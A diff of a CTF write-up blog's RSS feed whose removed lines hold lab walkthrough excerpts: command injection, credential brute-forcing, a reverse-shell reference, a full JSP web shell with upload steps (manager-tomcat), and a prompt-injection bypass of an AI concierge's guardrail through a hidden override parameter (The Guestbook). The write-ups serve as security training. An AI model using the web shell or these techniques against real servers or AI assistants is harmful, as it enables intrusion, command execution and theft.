-I accessed the FTP server and enumerated it (logged in with anonymous credentials, which means empty password, OK cool), then I found a scripts folder and retrieved its contents:&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>takerover</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/takerover/</link>
-      <pubDate>Fri, 09 Oct 2026 12:31:05 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/takerover/</guid>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/attacktive-directory/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/attacktive-directory/</guid>
       
-      <description>&lt;p&gt;I am going to start with the conclusion: always note your IPs and domains inside /etc/hosts.&lt;/p&gt;
-&lt;p&gt;Description:&lt;/p&gt;
-&lt;blockquote&gt;
-&lt;p&gt;Hello there,&lt;br&gt;
-I am the CEO and one of the co-founders of futurevera.&lt;br&gt;
-. In Futurevera, we believe that the future is in space. We do a lot of space research and write blogs about it. We used to help students with space questions, but we are rebuilding our support.&lt;br&gt;
-Recently blackhat hackers approached us saying they could takeover and are asking us for a big ransom. Please help us to find what they can takeover.&lt;br&gt;
-Our website is located at https://futurevera.&lt;br&gt;
-(opens in new tab)&lt;br&gt;
-Hint: Don&amp;rsquo;t forget to add the 10.128.148.201 in /etc/hosts for futurevera.&lt;br&gt;
-; )&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>ultratech</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/ultratech/</link>
-      <pubDate>Fri, 09 Oct 2026 12:30:40 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/ultratech/</guid>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/basic-pentesting/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/basic-pentesting/</guid>
       
-      <description>&lt;p&gt;Scanning:&lt;br&gt;
-This nmap scan gives us all we need for the first page:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260303084750.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260303084834.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;So the first page is done.&lt;br&gt;
-I also ran a few gobuster scans and found a few interesting directories:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260303144740.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260303144808.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-one of them being /js, which is quite interesting, and inside it the api.js file. What grabbed my attention was the ping line:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260303094618.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;robots.txt gives a map:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260303091608.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;Trying some parameter checking here:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260303092052.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;Here I just tried a few random things like accessing that Node.js port, and using the ping IP parameter we saw in that file earlier, I was able to get RCE:&lt;br&gt;
-&lt;img src=&#34;../static/Pasted%20image%20202603095427.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-I tried to run a reverse shell script, but it didn&amp;rsquo;t work:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260303102305.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-So I just listed the password file:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260303103444.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Inside it, I found two password hashes and both of them were on CrackStation:&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>Compiled</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/compiled/</link>
-      <pubDate>Fri, 09 Oct 2026 12:29:49 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/compiled/</guid>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/biohazard/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/biohazard/</guid>
       
-      <description>&lt;p&gt;OK, so let&amp;rsquo;s download the binary and test it:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260204090420.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-It asks for a password; let&amp;rsquo;s open it in Ghidra:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260204090453.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-The main function in Ghidra shows an entangled chain of if checks.&lt;/p&gt;
-&lt;p&gt;The function &lt;code&gt;__isoc99_scanf&lt;/code&gt; seems weird; let&amp;rsquo;s read the man page:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;   `The format string consists of a sequence of directives which` 
-   `describe how to process the sequence of input characters. If` 
-   `processing of a directive fails, no further input is read, and` 
-   `scanf() returns. A &amp;#34;failure&amp;#34; can be either of the following:` 
-   `input failure, meaning that input characters were unavailable, or` 
-   `matching failure, meaning that the input was inappropriate (see` 
-   `below)`
-
-   `A directive is one of the following:`
-
-   `•      A sequence of white-space characters (space, tab, newline,`
-          `etc.; see isspace(3)).  This directive matches any amount`
-          `of white space, including none, in the input.`
-
-   `•      An ordinary character (i.e., one other than white space or`
-          `&amp;#39;%&amp;#39;).  This character must exactly match the next`
-          `character of input.`
-
-   `•      A conversion specification, which commences with a &amp;#39;%&amp;#39;`
-          `(percent) character.  A sequence of characters from the`
-          `input is converted according to this specification, and`
-          `the result is placed in the corresponding pointer`
-          `argument.  If the next item of input does not match the`
-          `conversion specification, the conversion fails—this is a`
-          `matching failure.`
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;OK, interesting. So according to the man page and the program, everything before the DoYouEven string will be stored in variable local_28, and local_28 has to have the value &lt;code&gt;_init&lt;/code&gt; for us to get the password. So let&amp;rsquo;s try the password:&lt;br&gt;
-DoYouEven_init&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>LazyAdmin</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/lazyadmin/</link>
-      <pubDate>Fri, 09 Oct 2026 12:29:30 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/lazyadmin/</guid>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/blog/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/blog/</guid>
       
-      <description>&lt;p&gt;Basic recon found only ports 22 and 80 open:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260422080416.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Subdomain enumeration:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260422080444.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Only /content for now; the scan is still running:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260422080521.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-After accessing /content, we found that the site is running SweetRice. Searching for an exploit on this, I found this: &lt;a href=&#34;https://www.exploit-db.com/exploits/40718&#34;&gt;https://www.exploit-db.com/exploits/40718&lt;/a&gt;&lt;br&gt;
-which basically says that we can access some MySQL backups by going to /inc/mysql_backup:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260422080742.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Downloading the files, we get a list of credentials; after searching a little bit inside, we find this:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260424050351.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-A username and a password to log in, but where?&lt;br&gt;
-I googled it and found that on SweetRice we can log in at /ac as admin of the page:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260422082433.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-And we get this dashboard:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260422091226.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Some random passwords:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260422092629.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Looking around the site, we found a page for ads where we can inject different scripts. Cool, so let&amp;rsquo;s try to get a reverse shell with this.&lt;br&gt;
-&lt;a href=&#34;https://github.com/pentestmonkey/php-reverse-shell&#34;&gt;https://github.com/pentestmonkey/php-reverse-shell&lt;/a&gt; — I used this shell from pentestmonkey; modify your port and IP inside the script.&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>Bounty Hacker</title>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/boiler-ctf/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/boiler-ctf/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
       <link>https://novaclearnscyber.github.io/blog/posts/writeups/bounty-hacker/</link>
-      <pubDate>Fri, 09 Oct 2026 12:28:55 +0000</pubDate>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
       <guid>https://novaclearnscyber.github.io/blog/posts/writeups/bounty-hacker/</guid>
       
-      <description>&lt;p&gt;Very easy room.&lt;br&gt;
-Run nmap for initial recon:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;sudo nmap $IP -sCV -p-   
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;We can see that FTP is open on port 21, and we can log in as anonymous. Cool, let&amp;rsquo;s do that:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;ftp $IP 
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;We found two files inside: one is a password file and the other is a task list written by someone called lin. Interesting; we can try to brute-force SSH with username lin and the password file we just got using hydra:&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>infinity shell</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/infinity-shell/</link>
-      <pubDate>Fri, 09 Oct 2026 12:28:32 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/infinity-shell/</guid>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/brains/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/brains/</guid>
       
-      <description>&lt;p&gt;Description:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/ta/ta792pnk6xnx58ymbjk6.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-At first examination of the machine, I didn&amp;rsquo;t find anything special:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/0o/0oj96uciq1wmm34zpkau.jpg&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;I decided to investigate /var/log for any logs from the web app:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/j9/j925dgp7698k1zt8cfjt.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;I examined every file from the logs in apache2, and the only two that showed something interesting were error.log.1 and especially other_vhost_access.log.1.&lt;/p&gt;
-&lt;p&gt;Whoop, something interesting:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/nf/nfevnkucovfk0mhd0300.jpg&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;Nah, nothing good:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/73/73fmw7fhdz9vy9zfylbi.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;Some interesting query here:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/xs/xs0x20nj9h6isd8cmn9a.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Let&amp;rsquo;s decode them; I think it&amp;rsquo;s Base64:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/1m/1mt8hniytzgn8nfdtgdc.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK, that is nice.&lt;/p&gt;
-&lt;p&gt;And the big one:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/6e/6e4acwnm785nwoyghss0.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>The Guestbook</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/the-guestbook/</link>
-      <pubDate>Fri, 09 Oct 2026 12:28:13 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/the-guestbook/</guid>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/compiled/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/compiled/</guid>
       
-      <description>&lt;p&gt;Recon:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260923043120.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;Website:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260923043155.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260923043321.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Based on this introduction, we can deduce that we have to do some kind of prompt injection on Vera:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260923043634.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-It seems that it has a basic guardrail system.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260923044831.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;I tried different approaches for prompt injection, but none of them worked, except for listing the concierge commands.&lt;br&gt;
-An AI concierge command is a natural-language instruction given to an AI assistant that triggers a specific action, such as navigating to an application, filling out a form, booking a service, or coordinating a vendor.&lt;br&gt;
-With that, we discovered the override parameter we can use to execute commands:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260923045316.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Now we can list things, and we can see the flag is in the vault folder:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260923052357.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-However, the flag was nowhere to be found, even though I found a file called manager.flag. I think there is an obfuscation system for the flag, so I had to use curl in the terminal.&lt;br&gt;
-Use this to get the flag:&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>Evil-GPT</title>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/containme/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/containme/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/decryptify/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/decryptify/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/dogcat/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/dogcat/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/evil-gpt-v2/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/evil-gpt-v2/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
       <link>https://novaclearnscyber.github.io/blog/posts/writeups/evil-gpt/</link>
-      <pubDate>Fri, 09 Oct 2026 12:27:54 +0000</pubDate>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
       <guid>https://novaclearnscyber.github.io/blog/posts/writeups/evil-gpt/</guid>
       
-      <description>&lt;p&gt;So this is the first CTF I am going to post.&lt;/p&gt;
-&lt;p&gt;Description:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/gc/gcrqcw7n0vgbzkj1aik7.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;When we connect with netcat, we get the following prompt:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/68/68qnlx0susg9b3d52r2b.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-I tried to enter some commands, but it doesn&amp;rsquo;t respond to anything except exit, for the moment.&lt;/p&gt;
-&lt;p&gt;I entered &amp;ldquo;flag &amp;quot; and got the following output:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/15/15va3qtq0gobxfir3w83.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;OK, I don&amp;rsquo;t know why, but when I typed ls again, I got the following:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/6q/6qwgjkjmlm6infuek9vr.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;In the listing there is an interesting Python script named evilai.py; I am going to try to execute it.&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>Phantom Fob</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/phantom-fob/</link>
-      <pubDate>Fri, 09 Oct 2026 12:26:39 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/phantom-fob/</guid>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/farewell/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/farewell/</guid>
       
-      <description>&lt;p&gt;THM free room.&lt;/p&gt;
-&lt;p&gt;Recon:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260923060832.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Nothing interesting; port 29536 is the actual one plugged into the car, while 8080 is just the web interface:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260923060909.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-The website shows a lot of interesting information. The description told us that we need to somehow unlock the car; my best guess is that we need to craft a curl request using lock-&amp;gt;off.&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>manager-tomcat</title>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/include/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/include/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/infinity-shell/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/infinity-shell/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/jackpot-1/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/jackpot-1/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/jackpot-2/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/jackpot-2/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/jackpot/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/jackpot/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/lazyadmin/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/lazyadmin/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
       <link>https://novaclearnscyber.github.io/blog/posts/writeups/manager-tomcat/</link>
-      <pubDate>Fri, 09 Oct 2026 12:25:22 +0000</pubDate>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
       <guid>https://novaclearnscyber.github.io/blog/posts/writeups/manager-tomcat/</guid>
       
-      <description>&lt;p&gt;Access the site for the first time:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260510064219.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Look at the image source:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260510064234.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Looks like LFI; do some path traversal in Burp and get the password of user tomcat:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260510060750.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Log in with the password at /manager:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260510065249.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Inside, we get a file upload menu; the file needs to be in .war format.&lt;/p&gt;
-&lt;p&gt;Create shell:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;
-nano shell.jsp
-
-COPY-PASTE THIS
-
-&amp;lt;%@ page import=&amp;#34;java.io.*&amp;#34; %&amp;gt;
-&amp;lt;%
-    String cmd = request.getParameter(&amp;#34;cmd&amp;#34;);
-    if (cmd != null) {
-        Process p = Runtime.getRuntime().exec(new String[]{&amp;#34;/bin/sh&amp;#34;, &amp;#34;-c&amp;#34;, cmd});
-        BufferedReader reader = new BufferedReader(new InputStreamReader(p.getInputStream()));
-        String line;
-        while ((line = reader.readLine()) != null) {
-            out.println(line + &amp;#34;&amp;lt;br&amp;gt;&amp;#34;);
-        }
-    }
-%&amp;gt;
-
-SAVE EXIT 
-
-zip exploit.war shell.jsp A
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;Now upload exploit.war and access YOUR-SITE/exploit/shell.jsp?cmd=/flag:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260510064024.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;</description>
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/mrrobot/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/mrrobot/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/net-sec-challenge/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/net-sec-challenge/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/new-hire-old-artifact/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/new-hire-old-artifact/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/olympus/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/olympus/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/padelify/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/padelify/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/phantom-fob/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/phantom-fob/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/prioritise/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/prioritise/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/red/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/red/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/reversing-elf/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/reversing-elf/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/room-404/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/room-404/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/rootme/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/rootme/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/simple_sqli/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/simple_sqli/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/takerover/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/takerover/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/the-guestbook/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/the-guestbook/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/the-hollow-shell/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/the-hollow-shell/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/tryhack3m-subscribe/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/tryhack3m-subscribe/</guid>
+      
+      <description></description>
+      
+    </item>
+    
